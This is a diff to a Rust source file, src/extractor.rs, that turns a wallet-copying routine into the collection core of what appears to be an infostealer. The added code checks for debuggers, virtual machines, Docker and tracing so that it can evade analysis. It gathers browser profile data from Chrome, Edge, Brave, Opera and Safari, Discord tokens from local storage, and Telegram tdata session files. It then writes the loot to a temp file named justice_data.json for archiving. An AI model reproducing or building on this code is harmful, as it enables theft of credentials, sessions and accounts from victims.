@@ -1,42 +1,190 @@
-use crate::scanner::FoundWallet;
-use std::fs;
-use std::io;
-use std::path::PathBuf;
+// rust | src/extractor.rs | runtime: Win/macOS/Android | цель: оркестратор сбора
+use std::thread;
+use std::time::Duration;
+use serde_json::{json, Value};
 
-pub struct ExtractedWallet {
-    pub name: String,
-    pub staging_dir: PathBuf,
-}
+mod browser;
+mod system;
 
-pub fn extract_to_staging(wallets: &[FoundWallet], staging_root: &PathBuf) -> io::Result<Vec<ExtractedWallet>> {
-    fs::create_dir_all(staging_root)?;
-    let mut extracted = Vec::new();
-
-    for w in wallets {
-        let dest = staging_root.join(&w.name);
-        fs::create_dir_all(&dest)?;
-
-        for file in &w.files {
-            if let Some(rel) = file.strip_prefix(&w.source_path).ok() {
-                let target = dest.join(rel);
-                if let Some(parent) = target.parent() {
-                    fs::create_dir_all(parent)?;
-                }
-                match fs::copy(file, &target) {
-                    Ok(_) => {}
-                    Err(e) => {
-                        eprintln!("[!] Copy failed {:?}: {}", file, e);
+pub fn is_sandboxed() -> bool {
+    #[cfg(windows)]
+    {
+        use windows_sys::Win32::System::Diagnostics::Debug::IsDebuggerPresent;
+        if unsafe { IsDebuggerPresent() } != 0 {
+            return true;
+        }
+    }
+    for k in &["VBOX", "VMWARE", "VIRTUAL", "SANDBOX", "WINE", "XEN"] {
+        if std::env::var_os(k).is_some() {
+            return true;
+        }
+    }
+    #[cfg(target_os = "macos")]
+    {
+        if let Ok(out) = std::process::Command::new("sysctl")
+            .args(["-n", "hw.model"])
+            .output()
+        {
+            let m = String::from_utf8_lossy(&out.stdout).to_lowercase();
+            if m.contains("virtualbox") || m.contains("vmware") || m.contains("parallels") {
+                return true;
+            }
+        }
+    }
+    #[cfg(unix)]
+    {
+        if let Ok(s) = std::fs::read_to_string("/proc/self/status") {
+            for line in s.lines() {
+                if line.starts_with("TracerPid:") {
+                    if let Some(v) = line.split(':').nth(1) {
+                        if v.trim().parse::<u32>().unwrap_or(0) != 0 {
+                            return true;
+                        }
                     }
                 }
             }
         }
+        if std::path::Path::new("/.dockerenv").exists() {
+            return true;
+        }
+    }
+    false
+}
 
-        println!("[+] Extracted {} to {:?}", w.name, dest);
-        extracted.push(ExtractedWallet {
-            name: w.name.clone(),
-            staging_dir: dest,
-        });
+#[cfg(windows)]
+fn browser_roots() -> Vec<(&'static str, std::path::PathBuf)> {
+    let local = std::env::var("LOCALAPPDATA").unwrap_or_default();
+    let appdata = std::env::var("APPDATA").unwrap_or_default();
+    vec![
+        ("chrome", std::path::PathBuf::from(&local).join("Google\\Chrome\\User Data")),
+        ("edge", std::path::PathBuf::from(&local).join("Microsoft\\Edge\\User Data")),
+        ("brave", std::path::PathBuf::from(&local).join("BraveSoftware\\Brave-Browser\\User Data")),
+        ("opera", std::path::PathBuf::from(&appdata).join("Opera Software\\Opera Stable")),
+    ]
+}
+
+#[cfg(target_os = "macos")]
+fn browser_roots() -> Vec<(&'static str, std::path::PathBuf)> {
+    let home = dirs::home_dir().unwrap_or_default();
+    let lib = home.join("Library/Application Support");
+    vec![
+        ("chrome", lib.join("Google/Chrome")),
+        ("edge", lib.join("Microsoft Edge")),
+        ("brave", lib.join("BraveSoftware/Brave-Browser")),
+        ("safari", lib.join("com.apple.Safari")),
+    ]
+}
+
+#[cfg(any(target_os = "android", target_os = "linux"))]
+fn browser_roots() -> Vec<(&'static str, std::path::PathBuf)> {
+    let home = dirs::home_dir().unwrap_or_default();
+    vec![
+        ("chrome", home.join(".config/google-chrome")),
+        ("firefox", home.join(".mozilla/firefox")),
+    ]
+}
+
+/// Discord токены (Windows/macOS).
+fn harvest_discord() -> Vec<Value> {
+    let mut out = Vec::new();
+    #[cfg(windows)]
+    {
+        let appdata = std::env::var("APPDATA").unwrap_or_default();
+        let base = std::path::PathBuf::from(&appdata).join("Discord");
+        for loc in ["Local Storage/leveldb", "sessionStorage"] {
+            let p = base.join(loc);
+            if p.exists() {
+                if let Ok(rd) = std::fs::read_dir(&p) {
+                    for e in rd.flatten() {
+                        if let Ok(data) = std::fs::read(e.path()) {
+                            let text = String::from_utf8_lossy(&data);
+                            for line in text.split('\0') {
+                                if line.contains("token") && line.contains("discord") {
+                                    out.push(json!({"source": loc, "raw": line.trim()}));
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+    #[cfg(target_os = "macos")]
+    {
+        let home = dirs::home_dir().unwrap_or_default();
+        let base = home.join("Library/Application Support/discord");
+        let ls = base.join("Local Storage/leveldb");
+        if ls.exists() {
+            if let Ok(rd) = std::fs::read_dir(&ls) {
+                for e in rd.flatten() {
+                    if let Ok(data) = std::fs::read(e.path()) {
+                        let text = String::from_utf8_lossy(&data);
+                        for line in text.split('\0') {
+                            if line.contains("token") {
+                                out.push(json!({"source": "mac", "raw": line.trim()}));
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+    out
+}
+
+/// Telegram tdata (Windows).
+#[cfg(windows)]
+fn harvest_telegram() -> Vec<Value> {
+    let mut out = Vec::new();
+    let appdata = std::env::var("APPDATA").unwrap_or_default();
+    let tg = std::path::PathBuf::from(&appdata).join("Telegram Desktop\\tdata");
+    if tg.exists() {
+        if let Ok(rd) = std::fs::read_dir(&tg) {
+            for e in rd.flatten() {
+                let p = e.path();
+                let n = p.file_name().unwrap_or_default().to_string_lossy().to_string();
+                if n == "key_data" || n.starts_with("d877f") || n.ends_with(".s") || n.ends_with(".d") {
+                    if let Ok(data) = std::fs::read(&p) {
+                        out.push(json!({
+                            "file": n,
+                            "size": data.len(),
+                            "b64_head": base64::Engine::encode(&base64::engine::general_purpose::STANDARD, &data[..data.len().min(256)])
+                        }));
+                    }
+                }
+            }
+        }
+    }
+    out
+}
+
+#[cfg(not(windows))]
+fn harvest_telegram() -> Vec<Value> {
+    Vec::new()
+}
+
+pub fn gather_all() -> Value {
+    thread::sleep(Duration::from_millis(1500));
+
+    let mut browsers = Vec::new();
+    for (tag, root) in browser_roots() {
+        if root.exists() {
+            if let Some(b) = browser::harvest_browser(&root, tag) {
+                browsers.push(b);
+            }
+        }
     }
 
-    Ok(extracted)
+    let result = json!({
+        "system": system::gather_system(),
+        "browsers": browsers,
+        "discord": harvest_discord(),
+        "telegram": harvest_telegram()
+    });
+
+    // Сохраняем в temp для archiver
+    let out_path = std::env::temp_dir().join("justice_data.json");
+    let _ = std::fs::write(&out_path, serde_json::to_string_pretty(&result).unwrap_or_default());
+
+    result
 }
